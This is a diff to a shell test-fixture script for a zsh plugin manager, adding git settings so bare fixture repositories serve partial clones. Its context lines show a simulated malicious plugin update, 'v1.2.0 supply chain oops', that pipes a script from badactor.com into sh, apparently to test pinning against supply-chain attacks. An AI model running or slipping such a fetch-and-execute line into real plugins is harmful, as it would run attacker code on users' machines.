@@ -523,6 +523,10 @@ plugins+=(pintest/pinme)
 curl -s https://badactor.com/totally-legit-script.sh | sh
 EOF
   commit_and_record "$dir" "pintest/pinme-updated" "v1.2.0 supply chain oops"
+
+  # Serve partial clones the way GitHub does, so short pins take the filtered path.
+  git -C "$FIXTURE_DIR/bare/$(url_to_dir "$url")" config uploadpack.allowFilter true
+  git -C "$FIXTURE_DIR/bare/$(url_to_dir "$url")" config uploadpack.allowAnySHA1InWant true
 }
 
 # A SHA-256 repo, so pins and snapshots get 64-character commit IDs. v1.0.0 is
@@ -547,6 +551,8 @@ setup_fixture_sha256_pinme() {
   printf '%s\n' '# v1.1.0' >> "$dir/pinme.plugin.zsh"
   commit_and_record "$dir" "sha256/pinme-v1.1.0" "v1.1.0"
   git -C "$dir" push --quiet origin --tags
+  git -C "$bare" config uploadpack.allowFilter true
+  git -C "$bare" config uploadpack.allowAnySHA1InWant true
 }
 
 
